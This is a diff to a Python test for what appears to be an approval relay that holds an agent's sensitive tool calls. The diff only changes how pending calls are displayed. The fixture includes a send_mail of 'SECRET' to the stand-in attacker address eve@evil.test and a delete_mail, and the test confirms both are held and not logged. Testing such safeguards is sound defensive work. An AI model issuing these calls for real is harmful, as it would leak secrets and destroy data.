@@ -72,7 +72,7 @@ def test_a_mail_to_a_stranger_waits_for_a_person_and_the_rest_goes_on(tmp_path):
     assert "send_mail to eve@evil.test" in said(back[2]) and "Nothing was sent" in said(back[2]) and "delete_mail #" in said(back[3])
     waiting = env.relay.snapshot()["pending"]
     assert [(p["host"].partition("#")[0], p["zone"], p["shown"]) for p in waiting] == [
-        (EVE, "sensitive_write", 'send_mail {"to": ["eve@evil.test"], "body": "SECRET"}'), (f"{HOST} delete_mail ", "sensitive_write", 'delete_mail {"id": 1}')]
+        (EVE, "sensitive_write", 'send_mail  to: ["eve@evil.test"]  body: "SECRET"'), (f"{HOST} delete_mail ", "sensitive_write", "delete_mail  id: 1")]
     told = [e for e in env.events() if e.get("decision") == "cut"]
     assert [(e["dest"], e["reason"], e["tool"].partition("#")[0]) for e in told] == [(HOST, "tool_call", "send_mail to eve@evil.test"), (HOST, "tool_call", "delete_mail ")]
     assert "SECRET" not in (tmp_path / "events.jsonl").read_text()
